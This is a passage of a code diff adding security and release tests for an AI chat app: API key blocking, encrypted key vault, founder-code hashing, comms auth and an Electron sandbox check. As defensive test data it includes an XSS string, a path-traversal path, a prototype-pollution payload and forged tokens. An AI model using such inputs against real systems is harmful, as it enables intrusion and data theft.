+      Cookie: cookiePair,
+      'x-goog-api-key': 'AIzaSyFakeKeyMustBeBlocked123456',
+    },
+    body: JSON.stringify({ message: 'Hello' }),
+  });
+  assert.equal(headerKeyBlocked.status, 400);
+  assert.equal(headerKeyBlocked.json?.code, 'PERSONAL_KEY_FORBIDDEN_ON_BACKEND');
+
+  const bodyKeyBlocked = await fetchJson('/api/guest/chat/stream', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      Cookie: cookiePair,
+    },
+    body: JSON.stringify({ message: 'Hello', apiKey: 'AIzaSyFakeKeyMustBeBlocked123456' }),
+  });
+  assert.equal(bodyKeyBlocked.status, 400);
+  assert.equal(bodyKeyBlocked.json?.code, 'PERSONAL_KEY_FORBIDDEN_ON_BACKEND');
+
+  // 5. Server-side guest Gemini key is NEVER leaked in /api/guest/status response
+  assert.equal(/AIza[0-9A-Za-z\-_]{10,}/.test(status1.text), false);
+});
+
+// ============================================================================
+// STAGE 16: MULTI-PLATFORM RELEASE READINESS, NEON ROBOT ICONS & SECRET HYGIENE
+// ============================================================================
+test('Stage 16 [Release Readiness & Platform Packaging]: Neon Robot icons, composer layout fix, store configs, and zero leaked secrets in bundles', async () => {
+  const PNG_MAGIC = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]);
+  const ICO_MAGIC = Buffer.from([0x00, 0x00, 0x01, 0x00]);
+
+  const requiredPngs = [
+    'public/pwa-192x192.png',
+    'public/pwa-512x512.png',
+    'public/pwa-maskable-512x512.png',
+    'public/apple-touch-icon.png',
+    'public/favicon-32x32.png',
+    'desktop/windows/assets/icon.png',
+    'desktop/windows/assets/Square150x150Logo.png',
+    'desktop/windows/assets/Square44x44Logo.png',
+    'desktop/windows/assets/StoreLogo.png',
+    'android/app/src/main/res/mipmap-mdpi/ic_launcher.png',
+    'android/app/src/main/res/mipmap-xxxhdpi/ic_launcher_foreground.png',
+    'ios/App/App/Assets.xcassets/AppIcon.appiconset/AppIcon-1024.png',
+    'release/assets/app-icon-1024.png',
+    'release/assets/app-icon-512.png',
+    'release/assets/itch-cover-630x500.png',
+    'release/assets/play-feature-graphic-1024x500.png',
+  ];
+
+  for (const rel of requiredPngs) {
+    const abs = path.join(ROOT, rel);
+    assert.ok(fs.existsSync(abs), `Missing PNG asset: ${rel}`);
+    const header = fs.readFileSync(abs).subarray(0, 8);
+    assert.ok(header.equals(PNG_MAGIC), `Invalid PNG signature in ${rel}`);
+  }
+
+  for (const rel of ['public/favicon.ico', 'desktop/windows/assets/icon.ico']) {
+    const abs = path.join(ROOT, rel);
+    assert.ok(fs.existsSync(abs), `Missing ICO asset: ${rel}`);
+    const header = fs.readFileSync(abs).subarray(0, 4);
+    assert.ok(header.equals(ICO_MAGIC), `Invalid ICO signature in ${rel}`);
+  }
+
+  // ApexLogo uses the Neon Robot icon via BASE_URL (works on root web + itch.io relative builds)
+  const apexLogoSrc = fs.readFileSync(path.join(ROOT, 'src/components/ApexLogo.tsx'), 'utf8');
+  assert.ok(apexLogoSrc.includes('pwa-192x192.png'), 'ApexLogo must render pwa-192x192.png');
+  assert.ok(apexLogoSrc.includes('BASE_URL'), 'ApexLogo must resolve icon with import.meta.env.BASE_URL');
+
+  // ChatComposer desktop overflow buttons removed from inline toolbar
+  const composerSrc = fs.readFileSync(path.join(ROOT, 'src/components/ChatComposer.tsx'), 'utf8');
+  assert.equal(
+    composerSrc.includes('Direct Live Google Maps Toggle inside Chat'),
+    false,
+    'Overflowing inline Maps button must be removed to prevent desktop button collision'
+  );
+
+  // Release docs, metadata, Windows MSIX config, and iOS AppIcon manifest exist & parse cleanly
+  const meta = JSON.parse(fs.readFileSync(path.join(ROOT, 'release/STORE_METADATA.json'), 'utf8'));
+  assert.equal(meta.version, '1.0.0');
+  assert.equal(meta.packageId, 'ai.apexnova.app');
+
+  const winPkg = JSON.parse(fs.readFileSync(path.join(ROOT, 'desktop/windows/package.json'), 'utf8'));
+  assert.equal(winPkg.build.win.icon, 'assets/icon.ico');
+  assert.ok(
+    winPkg.build.win.target.some((t) => t.target === 'appx'),
+    'Windows package must include Microsoft Store appx/MSIX target'
+  );
+
+  const iosContents = JSON.parse(
+    fs.readFileSync(path.join(ROOT, 'ios/App/App/Assets.xcassets/AppIcon.appiconset/Contents.json'), 'utf8')
+  );
+  assert.equal(iosContents.images[0]?.filename, 'AppIcon-1024.png');
+
+  assert.ok(fs.existsSync(path.join(ROOT, 'release/RELEASE_GUIDE.md')));
+  assert.ok(fs.existsSync(path.join(ROOT, 'release/RELEASE_NOTES_v1.0.0.md')));
+  assert.ok(fs.existsSync(path.join(ROOT, 'release/microsoft-store/MICROSOFT_STORE_SUBMISSION.md')));
+
+  // Verify live server serves the new Neon Robot icon and favicon cleanly
+  const iconRes = await fetch(`${BASE_URL}/pwa-192x192.png`);
+  assert.equal(iconRes.status, 200);
+  const icoRes = await fetch(`${BASE_URL}/favicon.ico`);
+  assert.equal(icoRes.status, 200);
+
+  // Verify itch.io packager script and compiled dist/ output exist without shipping bloated pre-built ZIP archives
+  assert.ok(
+    fs.existsSync(path.join(ROOT, 'scripts/build-itch-bundle.sh')),
+    'itch.io HTML5 packager script must exist'
+  );
+  assert.ok(
+    fs.existsSync(path.join(ROOT, 'dist/index.html')),
+    'Production dist/index.html build must exist'
+  );
+
+  const distAssetsDir = path.join(ROOT, 'dist/assets');
+  if (fs.existsSync(distAssetsDir)) {
+    const serverKey = process.env.GEMINI_API_KEY || '';
+    const vaultSecret = process.env.PLUGIN_VAULT_SECRET || '';
+    for (const file of fs.readdirSync(distAssetsDir)) {
+      if (!file.endsWith('.js')) continue;
+      const body = fs.readFileSync(path.join(distAssetsDir, file), 'utf8');
+      if (serverKey.length > 10) {
+        assert.equal(body.includes(serverKey), false, `Server GEMINI_API_KEY leaked in dist/assets/${file}`);
+      }
+      if (vaultSecret.length > 10) {
+        assert.equal(body.includes(vaultSecret), false, `Server PLUGIN_VAULT_SECRET leaked in dist/assets/${file}`);
+      }
+      assert.equal(
+        body.includes('GEMINI_API_KEY') && body.includes('process.env.GEMINI_API_KEY'),
+        false,
+        `Server env lookup must not be bundled in dist/assets/${file}`
+      );
+    }
+  }
+});
+
+// ============================================================================
+// STAGE 17: CLAUDE REMOVAL, OPENAI BYOK/GUEST, FOUNDER CODE, ₹50 PLAN & COMMS SUITE
+// ============================================================================
+test('Stage 17 [Repair & Comms Suite]: Claude removed, OpenAI BYOK/Guest enforced, Founder Code env-driven, ₹50 plan exact, Comms auth & secret hygiene pass', async () => {
+  // 1. Anthropic/Claude completely removed from providers & models; OpenAI models present
+  const providersRes = await fetchJson('/api/providers');
+  assert.equal(providersRes.status, 200);
+  assert.equal(/anthropic|claude/i.test(providersRes.text), false, 'Anthropic/Claude must be completely removed from /api/providers');
+  assert.ok(
+    Array.isArray(providersRes.json?.providers) &&
+      providersRes.json.providers.some((p) => p.id === 'openai'),
+    'OpenAI provider must remain registered'
+  );
+  assert.ok(
+    Array.isArray(providersRes.json?.models) &&
+      providersRes.json.models.some((m) => m.id === 'gpt-4.1-mini'),
+    'OpenAI models must be present in /api/providers models list'
+  );
+
+  // 2. OpenAI BYOK endpoint rejects malformed keys & Guest endpoint blocks personal OpenAI keys
+  const badOpenAiRes = await fetchJson('/api/ai/byok/openai/validate', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      'X-Requested-With': 'XMLHttpRequest',
+      'X-User-OpenAI-Key': 'not-a-valid-key',
+    },
+    body: JSON.stringify({}),
+  });
+  assert.equal(badOpenAiRes.status, 400);
+  assert.equal(badOpenAiRes.json?.ok, false);
+
+  const guestBlockedHeader = await fetchJson('/api/guest/chat/stream', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      'X-User-OpenAI-Key': 'sk-proj-dummy-header-should-be-blocked-1234567890',
+    },
+    body: JSON.stringify({ message: 'Hello', model: 'gpt-4.1-mini' }),
+  });
+  assert.equal(guestBlockedHeader.status, 400);
+
+  const guestBlockedBody = validateGuestChatPayload({
+    message: 'Hello',
+    openaiApiKey: 'sk-proj-dummy-body-should-be-blocked-1234567890',
+  });
+  assert.equal(guestBlockedBody.ok, false);
+
+  // 3. Founder Code endpoint is env-driven or one-time scrypt-hashed claimable & never leaks secret values
+  const founderStatus = await fetchJson('/api/auth/founder-code/status');
+  assert.equal(founderStatus.status, 200);
+  assert.equal(typeof founderStatus.json?.configured, 'boolean');
+  assert.equal(typeof founderStatus.json?.canClaim, 'boolean');
+  assert.equal(typeof founderStatus.json?.unlocked, 'boolean');
+
+  const wrongCodeRes = await fetchJson('/api/auth/founder-code/verify', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      'X-Requested-With': 'XMLHttpRequest',
+    },
+    body: JSON.stringify({ code: '000000' }),
+  });
+  assert.ok(
+    wrongCodeRes.status === 401 || wrongCodeRes.status === 503 || wrongCodeRes.status === 429,
+    `Expected invalid/unconfigured founder code rejection, got ${wrongCodeRes.status}`
+  );
+
+  // Unit test one-time Founder Code claim, scrypt storage (never plaintext), second-claim lock, and env override
+  const twoFaFile = path.join(ROOT, 'data/owner-2fa.json');
+  const prevTwoFa = fs.existsSync(twoFaFile) ? fs.readFileSync(twoFaFile, 'utf8') : null;
+  const prevEnvFounder = process.env.FOUNDER_CODE;
+  const prevEnvPin = process.env.OWNER_2FA_PIN;
+  try {
+    delete process.env.FOUNDER_CODE;
+    delete process.env.OWNER_2FA_PIN;
+    if (fs.existsSync(twoFaFile)) fs.unlinkSync(twoFaFile);
+
+    assert.equal(canClaimStandaloneFounderCode(), true, 'Fresh server with no env PIN should allow one-time claim');
+
+    const weakClaim = claimStandaloneFounderCode('123456');
+    assert.equal(weakClaim.ok, false);
+    assert.equal(weakClaim.statusCode, 400);
+
+    const claimed = claimStandaloneFounderCode('849271');
+    assert.equal(claimed.ok, true);
+    assert.equal(verifyOwnerTwoFactorSessionToken(claimed.sessionToken), true);
+    assert.equal(canClaimStandaloneFounderCode(), false, 'Second claim must be locked immediately');
+
+    // Disk file must store scrypt hash only — never plaintext
+    const storedRaw = fs.readFileSync(twoFaFile, 'utf8');
+    assert.equal(storedRaw.includes('849271'), false, 'Founder code must NEVER be stored in plaintext on disk');
+
+    // Second claim rejected with 409
+    const secondClaim = claimStandaloneFounderCode('738291');
+    assert.equal(secondClaim.ok, false);
+    assert.equal(secondClaim.statusCode, 409);
+
+    // Wrong code rejected, claimed code verified
+    const badVerify = verifyStandaloneFounderCode('999111', 'test-stage17-ip');
+    assert.equal(badVerify.ok, false);
+    assert.equal(badVerify.statusCode, 401);
+
+    const goodVerify = verifyStandaloneFounderCode('849271', 'test-stage17-ip');
+    assert.equal(goodVerify.ok, true);
+    assert.equal(verifyOwnerTwoFactorSessionToken(goodVerify.sessionToken), true);
+
+    // process.env.FOUNDER_CODE always overrides claimed hash
+    process.env.FOUNDER_CODE = '592847';
+    assert.equal(verifyStandaloneFounderCode('849271', 'test-stage17-env-ip').ok, false);
+    assert.equal(verifyStandaloneFounderCode('592847', 'test-stage17-env-ip').ok, true);
+  } finally {
+    if (prevEnvFounder === undefined) delete process.env.FOUNDER_CODE;
+    else process.env.FOUNDER_CODE = prevEnvFounder;
+    if (prevEnvPin === undefined) delete process.env.OWNER_2FA_PIN;
+    else process.env.OWNER_2FA_PIN = prevEnvPin;
+    if (prevTwoFa !== null) {
+      fs.writeFileSync(twoFaFile, prevTwoFa, { encoding: 'utf8', mode: 0o600 });
+    } else if (fs.existsSync(twoFaFile)) {
+      fs.unlinkSync(twoFaFile);
+    }
+  }
+
+  // 4. Exact ₹50 subscription plan exists & prices cleanly to 5000 paise in India
+  const miniPlan = DEFAULT_SHOP_ITEMS.find((item) => item.id === 'sub_mini_50');
+  assert.ok(miniPlan, 'Expected ₹50 subscription tier sub_mini_50 in DEFAULT_SHOP_ITEMS');
+  assert.equal(miniPlan.fixedInrPaise, 5000);
+  const inrPaise = convertShopItemPriceToRegion(miniPlan, 'IN');
+  assert.equal(inrPaise, 5000);
+  assert.equal(formatRegionalMoney(inrPaise, 'IN'), '₹50');
+
+  // 5. Communications Suite endpoints enforce Firebase Auth & VAPID status never leaks private key
+  for (const route of [
+    '/api/comms/ice-config',
+    '/api/comms/calls',
+    '/api/comms/preferences',
+    '/api/comms/blocks',
+  ]) {
+    const res = await fetchJson(route);
+    assert.equal(res.status, 401, `Expected 401 on ${route} without auth, got ${res.status}`);
+  }
+
+  const reportNoAuth = await fetchJson('/api/comms/reports', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ targetUid: 'u_test', details: 'test' }),
+  });
+  assert.equal(reportNoAuth.status, 401);
+
+  const vapidStatus = await fetchJson('/api/push/vapid-status');
+  assert.equal(vapidStatus.status, 200);
+  assert.equal(vapidStatus.text.toLowerCase().includes('privatekey'), false, 'VAPID status must never leak privateKey');
+
+  // 6. Secret hygiene: public/assets/aistudio must never contain .env or secret files (only safe static image assets allowed)
+  const aistudioDir = path.join(ROOT, 'public/assets/aistudio');
+  if (fs.existsSync(aistudioDir)) {
+    for (const fname of fs.readdirSync(aistudioDir)) {
+      assert.equal(
+        /^\.env|\.(env|key|pem|json|txt)$/i.test(fname),
+        false,
+        `Forbidden non-media/secret file in public/assets/aistudio: ${fname}`
+      );
+    }
+  }
+  const founderFileSrc = fs.readFileSync(path.join(ROOT, 'server/ownerTwoFactor.ts'), 'utf8');
+  assert.equal(founderFileSrc.includes('261815'), false, 'Founder code must NEVER be hardcoded');
+});
+
+// ============================================================================
+// STAGE 18: ZERO-COST COMMS SUITE, WEBRTC STUN, PUSH FILTERING & LIVE WS SIGNALING
+// ============================================================================
+test('Stage 18 [Zero-Cost Comms, Calling & Web Push]: Free STUN-only policy, commsStore lifecycle, mute/avatar validation, push prefs, and WS signaling auth', async () => {
+  // 1. Verify Zero-Cost STUN-only ICE config when TURN env vars are unset
+  const prevTurnUrl = process.env.TURN_URL;
+  const prevTurnUser = process.env.TURN_USERNAME;
+  const prevTurnCred = process.env.TURN_CREDENTIAL;
+  try {
+    delete process.env.TURN_URL;
+    delete process.env.TURN_USERNAME;
+    delete process.env.TURN_CREDENTIAL;
+
+    const ice = getIceServerConfig();
+    assert.equal(ice.turnConfigured, false, 'Zero-cost default must NOT enable any TURN relay');
+    assert.equal(ice.zeroCostMode, true);
+    assert.equal(ice.iceServers.length, 1);
+    assert.ok(Array.isArray(ice.iceServers[0].urls) && ice.iceServers[0].urls.length === 4);
+    for (const u of ice.iceServers[0].urls) {
+      assert.ok(String(u).startsWith('stun:'), `Expected free STUN URL, got ${u}`);
+    }
+    assert.equal(ice.iceServers[0].username, undefined, 'Must never invent fake TURN username');
+    assert.equal(ice.iceServers[0].credential, undefined, 'Must never invent fake TURN credential');
+    assert.ok(ice.turnRequiredMessage.toLowerCase().includes('turn'));
+  } finally {
+    if (prevTurnUrl !== undefined) process.env.TURN_URL = prevTurnUrl;
+    if (prevTurnUser !== undefined) process.env.TURN_USERNAME = prevTurnUser;
+    if (prevTurnCred !== undefined) process.env.TURN_CREDENTIAL = prevTurnCred;
+  }
+
+  // 2. Unit test commsStore lifecycle (preferences, blocking, reporting, read receipts,
+  //    per-group mute, group avatar strict validation, call history) with clean file restore
+  const commsFile = path.join(ROOT, 'data/comms-state.json');
+  const prevComms = fs.existsSync(commsFile) ? fs.readFileSync(commsFile, 'utf8') : null;
+  const uidA = `test_comms_a_${Date.now()}`;
+  const uidB = `test_comms_b_${Date.now()}`;
+  const srvId = `srv_stage18_${Date.now()}`;
+  try {
+    // Preferences & push filtering
+    const prefs = updateUserCommsPreferences(uidA, {
+      whoCanMessage: 'friends_only',
+      notifyDms: true,
+      notifyGroups: false,
+      notifyCalls: true,
+    });
+    assert.equal(prefs.whoCanMessage, 'friends_only');
+    assert.equal(getUserCommsPreferences(uidA).notifyGroups, false);
+
+    assert.equal(
+      shouldAllowPushForUser(uidA, { kind: 'message', title: 'DM', body: 'hi', isDirectMessage: true }),
+      true
+    );
+    assert.equal(
+      shouldAllowPushForUser(uidA, { kind: 'message', title: 'Grp', body: 'hi', isDirectMessage: false }),
+      false
+    );
+
+    // Per-group mute overrides DM/group/call push notifications for that serverId
+    assert.equal(isServerMutedForUser(uidA, srvId), false);
+    setServerMutedForUser(uidA, srvId, true);
+    assert.equal(isServerMutedForUser(uidA, srvId), true);
+    assert.equal(
+      shouldAllowPushForUser(uidA, {
+        kind: 'message',
+        title: 'Muted DM',
+        body: 'hi',
+        serverId: srvId,
+        isDirectMessage: true,
+      }),
+      false,
+      'Muted conversation must suppress Web Push alerts'
+    );
+    setServerMutedForUser(uidA, srvId, false);
+    assert.equal(isServerMutedForUser(uidA, srvId), false);
+
+    // Group avatar validation blocks XSS, external URLs, and path traversal
+    assert.throws(() => setGroupAvatar(srvId, 'javascript:alert(1)'), /uploaded/i);
+    assert.throws(() => setGroupAvatar(srvId, 'https://evil.example/a.png'), /uploaded/i);
+    assert.throws(() => setGroupAvatar(srvId, '/api/uploads/media/../../secret.png'), /uploaded/i);
+    assert.equal(setGroupAvatar(srvId, '/api/uploads/media/group_icon_123.png'), '/api/uploads/media/group_icon_123.png');
+    assert.equal(getGroupAvatar(srvId), '/api/uploads/media/group_icon_123.png');
+    assert.equal(setGroupAvatar(srvId, ''), '');
+
+    // Blocking & unblocking
+    blockUser(uidA, uidB);
+    assert.equal(isBlockedEitherWay(uidA, uidB), true);
+    assert.equal(isBlockedEitherWay(uidB, uidA), true);
+    assert.ok(listBlockedUsers(uidA).includes(uidB));
+    unblockUser(uidA, uidB);
+    assert.equal(isBlockedEitherWay(uidA, uidB), false);
+
+    // Abuse reporting
+    const report = submitCommsAbuseReport({
+      reporterUid: uidA,
+      targetUid: uidB,
+      serverId: srvId,
+      category: 'spam',
+      details: 'Automated Stage 18 spam report test',
+    });
+    assert.ok(report.id.startsWith('rep_'));
+
+    // Read receipts
+    const readAt = Date.now();
+    const receipts = markServerReadForUser(srvId, uidA, readAt);
+    assert.equal(receipts[uidA], readAt);
+    assert.equal(getServerReadReceipts(srvId)[uidA], readAt);
+
+    // Call history lifecycle: ringing -> active -> completed AND missed/declined
+    const started = recordCallStarted({
+      serverId: srvId,
+      serverName: 'Stage 18 Room',
+      isDirectMessage: true,
+      callerUid: uidA,
+      callerName: 'Alice',
+      participantUids: [uidA, uidB],
+      videoEnabled: true,
+    });
+    assert.equal(started.status, 'ringing');
+    const answered = markCallAnswered(srvId, uidB);
+    assert.equal(answered?.status, 'active');
+    const ended = markCallEnded(srvId, 'completed');
+    assert.equal(ended?.status, 'completed');
+    assert.ok((ended?.durationSec || 0) >= 1);
+
+    recordCallStarted({
+      serverId: `${srvId}_2`,
+      serverName: 'Stage 18 Missed',
+      isDirectMessage: true,
+      callerUid: uidA,
+      callerName: 'Alice',
+      participantUids: [uidA, uidB],
+      videoEnabled: false,
+    });
+    const declined = markCallEnded(`${srvId}_2`, 'declined');
+    assert.equal(declined?.status, 'declined');
+    assert.equal(declined?.durationSec, 0);
+
+    const historyB = listCallHistoryForUser(uidB, 10);
+    assert.ok(historyB.some((c) => c.serverId === srvId && c.status === 'completed'));
+    assert.ok(historyB.some((c) => c.serverId === `${srvId}_2` && c.status === 'declined'));
+  } finally {
+    if (prevComms !== null) {
+      fs.writeFileSync(commsFile, prevComms, { encoding: 'utf8', mode: 0o600 });
+    } else if (fs.existsSync(commsFile)) {
+      fs.unlinkSync(commsFile);
+    }
+  }
+
+  // 3. VAPID public key endpoint works cleanly & never leaks private key
+  const vapidPub = await fetchJson('/api/push/vapid-public-key');
+  assert.equal(vapidPub.status, 200);
+  assert.ok(typeof vapidPub.json?.publicKey === 'string' && vapidPub.json.publicKey.length > 40);
+  assert.equal(vapidPub.text.toLowerCase().includes('private'), false);
+
+  // 4. Mute & server edit endpoints strictly require auth
+  const mutesNoAuth = await fetchJson('/api/comms/mutes');
+  assert.equal(mutesNoAuth.status, 401);
+  const mutePutNoAuth = await fetchJson('/api/servers/fake_room/mute', {
+    method: 'PUT',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ muted: true }),
+  });
+  assert.equal(mutePutNoAuth.status, 401);
+
+  // 5. Live WebSocket /ws/multiplayer handshake & auth rejection test
+  const wsUrl = BASE_URL.replace(/^http/i, 'ws') + '/ws/multiplayer';
+  await new Promise((resolve, reject) => {
+    const ws = new WebSocket(wsUrl);
+    const received = [];
+    const timer = setTimeout(() => {
+      try {
+        ws.close();
+      } catch {
+        // ignore
+      }
+      reject(new Error('WebSocket Stage 18 test timed out'));
+    }, 6000);
+
+    ws.on('message', (raw) => {
+      const msg = JSON.parse(raw.toString('utf8'));
+      received.push(msg);
+      if (msg.type === 'connected') {
+        ws.send(JSON.stringify({ type: 'auth', idToken: 'forged.invalid.jwt.token.value.1234567890' }));
+      } else if (msg.type === 'auth:error') {
+        clearTimeout(timer);
+        ws.close();
+        assert.ok(received.some((m) => m.type === 'connected'));
+        resolve();
+      }
+    });
+    ws.on('error', (err) => {
+      clearTimeout(timer);
+      reject(err);
+    });
+  });
+});
+
+// ============================================================================
+// STAGE 19: MULTI-PLATFORM RELEASE, ZERO-COST INFRASTRUCTURE & PARSER HARDENING
+// ============================================================================
+test('Stage 19 [Multi-Platform, Zero-Cost & Parser Hardening]: Docker imports, Render free plan, CI workflow, Electron permissions & XLSX prototype guard', async () => {
+  // 1. Dockerfile includes all server runtime imports including src/lib/regionalPricing.ts
+  const dockerfile = fs.readFileSync(path.resolve('Dockerfile'), 'utf8');
+  assert.ok(dockerfile.includes('src/lib/regionalPricing.ts'), 'Dockerfile must copy src/lib/regionalPricing.ts');
+  assert.ok(dockerfile.includes('src/lib/firebase-admin.ts'), 'Dockerfile must copy src/lib/firebase-admin.ts');
+  assert.ok(dockerfile.includes('USER apexnova'), 'Dockerfile must run as non-root user');
+
+  // 2. render.yaml strictly honors Zero-Cost Policy (plan: free) and avoids missing package-lock.json npm ci failure
+  const renderYaml = fs.readFileSync(path.resolve('render.yaml'), 'utf8');
+  assert.match(renderYaml, /plan:\s*free/i, 'render.yaml must use plan: free (zero-cost policy)');
+  assert.equal(renderYaml.includes('plan: starter'), false, 'render.yaml must not configure paid starter plan');
+  assert.equal(renderYaml.includes('npm ci'), false, 'render.yaml must not fail on missing package-lock.json');
+
+  // 3. GitHub Actions CI does not break on missing package-lock.json and lints firestore.rules
+  const ciYaml = fs.readFileSync(path.resolve('.github/workflows/ci.yml'), 'utf8');
+  assert.equal(ciYaml.includes('npm ci'), false, 'CI must not use npm ci without package-lock.json');
+  assert.equal(ciYaml.includes("cache: 'npm'"), false, 'CI must not require npm lockfile cache');
+  assert.ok(ciYaml.includes('eslint firestore.rules'), 'CI must lint firestore.rules');
+  assert.ok(ciYaml.includes('build:itch'), 'CI must verify itch.io HTML5 bundle');
+
+  // 4. Windows Electron wrapper enforces sandbox, contextIsolation, nodeIntegration: false, and origin-scoped permission handlers
+  const electronMain = fs.readFileSync(path.resolve('desktop/windows/main.cjs'), 'utf8');
+  assert.ok(electronMain.includes('nodeIntegration: false'));
+  assert.ok(electronMain.includes('contextIsolation: true'));
+  assert.ok(electronMain.includes('sandbox: true'));
+  assert.ok(electronMain.includes('setPermissionRequestHandler'));
+  assert.ok(electronMain.includes('setPermissionCheckHandler'));
+
+  // 5. Spreadsheet parser strips prototype-pollution keys and enforces 5 MB size limit
+  const { sanitizeSpreadsheetRow, parseUploadedFile } = await import('../server/fileParser.ts');
+  const malicious = JSON.parse('{"__proto__":{"polluted":true},"constructor":{"bad":1},"prototype":{"x":1},"Revenue":420}');
+  const cleaned = sanitizeSpreadsheetRow(malicious);
+  assert.equal(cleaned.Revenue, 420);
+  assert.equal('__proto__' in cleaned, false);
+  assert.equal('constructor' in cleaned, false);
+  assert.equal('prototype' in cleaned, false);
+  assert.equal(({}).polluted, undefined, 'Object.prototype must never be polluted');
+
+  await assert.rejects(
+    () =>
+      parseUploadedFile({
+        originalname: 'huge.xlsx',
+        mimetype: 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet',
+        size: 6 * 1024 * 1024,
+        buffer: Buffer.alloc(6 * 1024 * 1024),
+      }),
+    /5 MB safety limit/i
+  );
+
+  // 6. Health endpoint reports databaseConfigured boolean cleanly without exposing credentials
+  const health = await fetchJson('/api/health');
+  assert.equal(health.status, 200);
+  assert.equal(typeof health.json?.databaseConfigured, 'boolean');
+  assert.equal(health.text.includes('SQL_PASSWORD'), false);
+});
+
+// ============================================================================
+// STAGE 20: PERSISTENT ENCRYPTED API KEY VAULT, HYPER/PLAN/MAX/DEFAULT MODES & SPEED
+// ============================================================================
+test('Stage 20 [Persistent API Key Vault & Chat Modes]: AES-256-GCM vault isolation, auth guards, logout persistence, and Hyper/Plan/Max/Default modes', async () => {
+  const {
+    getUserApiKeysFromVault,
+    saveUserApiKeysToVault,
+    deleteUserApiKeyFromVault,
+  } = await import('../server/userKeyVault.ts');
+
+  const vaultFile = path.resolve('data/user-api-keys-vault.json');
+  const prevVault = fs.existsSync(vaultFile) ? fs.readFileSync(vaultFile, 'utf8') : null;
+  const uidA = `stage20_user_a_${Date.now()}`;
+  const uidB = `stage20_user_b_${Date.now()}`;
+  const fakeGemini = 'AIzaSyStage20VaultTestGeminiKey1234567890';
+  const fakeOpenAI = 'sk-proj-Stage20VaultTestOpenAIKey1234567890ABCDEF';
+
+  try {
+    // 1. Save keys for uidA and verify decryption + ciphertext-at-rest + UID isolation
+    saveUserApiKeysToVault(uidA, { geminiKey: fakeGemini, openaiKey: fakeOpenAI });
+    const loadedA = getUserApiKeysFromVault(uidA);
+    assert.equal(loadedA.geminiKey, fakeGemini);
+    assert.equal(loadedA.openaiKey, fakeOpenAI);
+
+    const rawDisk = fs.readFileSync(vaultFile, 'utf8');
+    assert.equal(rawDisk.includes(fakeGemini), false, 'Vault file must never store plaintext Gemini key');
+    assert.equal(rawDisk.includes(fakeOpenAI), false, 'Vault file must never store plaintext OpenAI key');
+
+    const loadedB = getUserApiKeysFromVault(uidB);
+    assert.equal(loadedB.geminiKey, null, 'User B must not see User A Gemini key');
+    assert.equal(loadedB.openaiKey, null, 'User B must not see User A OpenAI key');
+
+    // 2. Single-provider deletion preserves the other key
+    deleteUserApiKeyFromVault(uidA, 'gemini');
+    const afterDelGemini = getUserApiKeysFromVault(uidA);
+    assert.equal(afterDelGemini.geminiKey, null);
+    assert.equal(afterDelGemini.openaiKey, fakeOpenAI);
+
+    deleteUserApiKeyFromVault(uidA, 'all');
+    const afterDelAll = getUserApiKeysFromVault(uidA);
+    assert.equal(afterDelAll.geminiKey, null);
+    assert.equal(afterDelAll.openaiKey, null);
+  } finally {
+    if (prevVault !== null) {
+      fs.writeFileSync(vaultFile, prevVault, { encoding: 'utf8', mode: 0o600 });
+    } else if (fs.existsSync(vaultFile)) {
+      fs.unlinkSync(vaultFile);
+    }
+  }
+
+  // 3. /api/user/api-keys endpoints strictly require valid Firebase auth
+  const getNoAuth = await fetchJson('/api/user/api-keys');
+  assert.equal(getNoAuth.status, 401);
+
+  const putNoAuth = await fetchJson('/api/user/api-keys', {
+    method: 'PUT',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ geminiKey: fakeGemini }),
+  });
+  assert.equal(putNoAuth.status, 401);
+
+  const delNoAuth = await fetchJson('/api/user/api-keys/gemini', { method: 'DELETE' });
+  assert.equal(delNoAuth.status, 401);
+
+  const getForged = await fetchJson('/api/user/api-keys', {
+    headers: { Authorization: 'Bearer forged.jwt.stage20' },
+  });
+  assert.equal(getForged.status, 401);
+
+  // 4. Frontend always remembers Gemini & OpenAI keys by default and preserves them on logout
+  const geminiModalSrc = fs.readFileSync(path.resolve('src/components/ConnectGeminiKeyScreen.tsx'), 'utf8');
+  assert.ok(geminiModalSrc.includes('useState(true)'), 'ConnectGeminiKeyScreen must default rememberOnDevice to true');
+
+  const openaiModalSrc = fs.readFileSync(path.resolve('src/components/ConnectOpenAIKeyModal.tsx'), 'utf8');
+  assert.ok(openaiModalSrc.includes('useState(true)'), 'ConnectOpenAIKeyModal must default rememberOnDevice to true');
+
+  const appSrc = fs.readFileSync(path.resolve('src/App.tsx'), 'utf8');
+  const signOutIdx = appSrc.indexOf('const handleSignOut = async () => {');
+  assert.ok(signOutIdx > 0, 'handleSignOut must exist in App.tsx');
+  const signOutSlice = appSrc.slice(signOutIdx, signOutIdx + 800);
+  assert.equal(
+    signOutSlice.includes('clearPersonalKey'),
+    false,
+    'handleSignOut must NOT wipe remembered personal API keys across logout/re-login'
+  );
+
+  // 5. ChatComposer exposes Default, Plan, Max, Hyper + Studio Build App and zero invalid gemini-3.8-flash text model refs
+  const composerSrc = fs.readFileSync(path.resolve('src/components/ChatComposer.tsx'), 'utf8');
+  assert.ok(composerSrc.includes("label: 'Default'"));
+  assert.ok(composerSrc.includes("label: 'Plan'"));
+  assert.ok(composerSrc.includes("label: 'Max'"));
+  assert.ok(composerSrc.includes("label: 'Hyper'"));
+  assert.ok(composerSrc.includes('Build App'));
+
+  const serverSrc = fs.readFileSync(path.resolve('server.ts'), 'utf8');
+  assert.ok(serverSrc.includes("'plan'"), 'server.ts VALID_PERF_MODES must include plan');
+
+  const geminiProvSrc = fs.readFileSync(path.resolve('server/providers/geminiProvider.ts'), 'utf8');
+  const byokGeminiSrc = fs.readFileSync(path.resolve('server/byokGeminiProxy.ts'), 'utf8');
+  assert.equal(
+    /['"]gemini-3\.8-flash['"]/.test(geminiProvSrc),
+    false,
+    'geminiProvider.ts must not attempt invalid gemini-3.8-flash text model'
+  );
+  assert.equal(
+    /['"]gemini-3\.8-flash['"]/.test(byokGeminiSrc),
+    false,
